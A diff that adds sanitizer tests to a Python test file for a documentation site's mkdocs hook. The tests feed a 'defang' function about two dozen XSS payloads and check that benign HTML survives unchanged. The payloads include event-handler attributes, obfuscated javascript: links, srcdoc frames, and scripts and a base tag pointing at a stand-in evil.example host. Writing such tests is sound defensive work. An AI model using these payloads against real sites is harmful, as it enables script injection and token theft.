@@ -328,6 +328,52 @@ def test_hook():
     print("\n[mkdocs hook]")
     check(hook.loosen("text\n- a\n- b\n") == "text\n\n- a\n- b\n", "loosen: blank line inserted before a list")
     check(hook.loosen("```\ntext\n- a\n```\n") == "```\ntext\n- a\n```\n", "loosen: fences untouched")
+    # a note is text, not a program: raw html in a note must not run on the site's origin (the edit token lives there)
+    import re as _re
+    df = hook.defang
+    for bad, why in (
+            ('<img src=x onerror=alert(1)>', "onerror, unquoted"),
+            ('<img src="x" onerror="alert(1)">', "onerror, quoted"),
+            ("<img src='x' OnError='alert(1)'>", "handler name in any case"),
+            ('<img/onerror=alert(1)/src=x>', "`/` as the separator"),
+            ('<svg onload=alert(1)><circle r=1 /></svg>', "svg onload"),
+            ('<div title=">" onclick="alert(1)">x</div>', "`>` inside a quoted value before the handler"),
+            ('<details ontoggle=alert(1) open>x</details>', "ontoggle"),
+            ('<a href="javascript:alert(1)">x</a>', "javascript: link"),
+            ('<a href="  JaVa\tScRiPt:alert(1)">x</a>', "scheme with case, tab and leading space"),
+            ('<a href="java&#115;cript:alert(1)">x</a>', "scheme hidden by an entity"),
+            ('<a href="&#x6A;avascript&colon;alert(1)">x</a>', "scheme and colon as entities"),
+            ('<iframe src="data:text/html,<script>alert(1)</script>"></iframe>', "data:text/html frame"),
+            ('<iframe srcdoc="<script>alert(1)</script>"></iframe>', "srcdoc"),
+            ('<form action="javascript:alert(1)"><button formaction=javascript:alert(2)>x</button></form>', "form action and formaction"),
+            ('<svg><a xlink:href="javascript:alert(1)"><text>x</text></a></svg>', "svg xlink:href"),
+            ('<svg><animate attributeName=href to="javascript:alert(1)" /></svg>', "svg animate to="),
+            ('<script>alert(1)</script>', "inline script"),
+            ('<SCRIPT SRC="https://evil.example/x.js"></SCRIPT>', "external script, caps"),
+            ('<script type="module">import("https://evil.example/x.js")</script>', "module script"),
+            ('<script>location.replace("javascript:alert(1)")</script>', "the redirect shape with a script url"),
+            ('<script>location.replace("board.html");alert(1)</script>', "the redirect shape plus a second statement"),
+            ('<script>location.replace("x"+alert(1))</script>', "the redirect shape with a call inside"),
+            ('<script >alert(1)', "unclosed script"),
+            ('<base href="https://evil.example/">', "base tag"),
+    ):
+        out = df(f"<p>keep me</p>{bad}<p>tail</p>")
+        live = _re.search(r"<script|\son\w+\s*=|/on\w+\s*=|srcdoc|<base|(?:href|src|action|to)\s*=\s*[\"']?\s*(?:j|&#)|alert\(\d\)[^<]*>", out, _re.I)
+        check(not live and "<p>keep me</p>" in out and "<p>tail</p>" in out, f"defang: {why} -> dead, rest of the page kept")
+    for good, why in (
+            ('<p>plain <a href="x.html#a">link</a> <img src="a.png" alt="on=1"></p>', "plain html"),
+            ('<a href="https://x.example/?a=1&amp;b=2" title="turn online=yes onward">x</a>', "`on...=` text inside a quoted title"),
+            ('<p>code: <code>&lt;img onerror=alert(1)&gt;</code> · <code>javascript:void(0)</code></p>', "handlers shown as code"),
+            ('<pre><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></pre>', "a script in a code block"),
+            ('<div class="kb-tl"><script type="application/json" class="kb-tl-data">{"a":"\\u003cb onx=1>"}</script></div>', "a json data block"),
+            ('<script>location.replace("http://localhost:8020/board.html#v=wip");</script>', "a plain redirect one-liner"),
+            ('<script>location.replace("../x/y.html"+location.hash)</script>', "the alias stub redirect"),
+            ('<a href="mailto:a@b.example">m</a> <img src="data:image/png;base64,AAAA">', "mailto and a data image"),
+            ('<input type="checkbox" disabled checked> <br/> <hr />', "bare attributes and self-closing tags"),
+            ('<details open><summary>s</summary>x</details>', "details open"),
+    ):
+        check(df(good) == good, f"defang: {why} -> byte-identical")
+    check(df(hook.stub_html("a/old.md", "b/new.md")) == hook.stub_html("a/old.md", "b/new.md"), "defang: the real alias stub survives")
     c = hook.callouts("> [!tip]+ Nice\n> body\n")
     check(c.startswith('???+ tip "Nice"') and "    body" in c, "callout -> Material admonition")
     al = {"dup.md": "a.md", "sub/AGENTS.md": "a.md"}
